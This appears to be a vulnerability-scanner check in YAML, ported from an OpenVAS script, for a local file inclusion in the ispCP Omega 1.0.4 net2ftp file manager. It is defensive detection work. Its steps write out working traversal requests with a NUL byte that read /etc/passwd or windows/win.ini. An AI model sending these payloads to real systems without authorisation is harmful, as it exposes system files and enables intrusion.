@@ -1,0 +1,121 @@
+# ispCP Omega filemanager (net2ftp) application_skinsdir local file inclusion (no CVE)
+#
+# tools/filemanager/skins/mobile/admin1.template.php includes a file built from the net2ftp_globals[application_skinsdir]
+# parameter; traversal plus a NUL byte reads arbitrary files (ispCP Omega 1.0.4).
+#
+# Detection (QoD 75), under /ispcp and the web root:
+#   1. index.php shows "Powered by <a ...>ispCP Omega".
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_ispcp_38644.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100526); improvement: nonexistent-file control, read-only proof (no remote inclusion).
+uid: 3a58aefd-5c8c-4250-938e-d71b1ff388d1
+name: "ispCP Omega filemanager application_skinsdir local file inclusion"
+description: |
+  The net2ftp file manager shipped with ispCP Omega 1.0.4 includes a template path built from the
+  net2ftp_globals[application_skinsdir] parameter without sanitising it, so a traversal sequence ending in a NUL
+  byte reads local files.
+
+  This check confirms the ispCP Omega login page under /ispcp and the web root, then requests the mobile admin
+  template with a traversal to /etc/passwd or windows/win.ini and reports the application when the reply holds the
+  file. The same request for a file that cannot exist must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [ispcp, net2ftp, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/38644"
+  # OpenVAS/Greenbone NASL 2010/gb_ispcp_38644.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/ispcp", ""]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && type_of(page.body) == "string" && ereg("(?i)Powered by <a[^>]+>ispCP Omega", page.body)'
+    send: "GET {{dir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && type_of(page.body) == "string" && ereg("(?i)Powered by <a[^>]+>ispCP Omega", page.body)'
+    send: "GET {{dir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected || wi.connected'
+    send: "GET {{dir}}/tools/filemanager/skins/mobile/admin1.template.php?net2ftp_globals[application_skinsdir]=../../../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "ispCP Omega filemanager application_skinsdir local file inclusion"
+        description: "The mobile admin template of the ispCP Omega file manager returned a local file for a traversal in net2ftp_globals[application_skinsdir], while the same request for a file that does not exist did not."
+        remediation: "Upgrade ispCP Omega (or remove tools/filemanager), and run PHP with magic_quotes/NUL-byte protection of a current release."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/tools/filemanager/skins/mobile/admin1.template.php with net2ftp_globals[application_skinsdir] traversal returned a local file"
+      stop: true
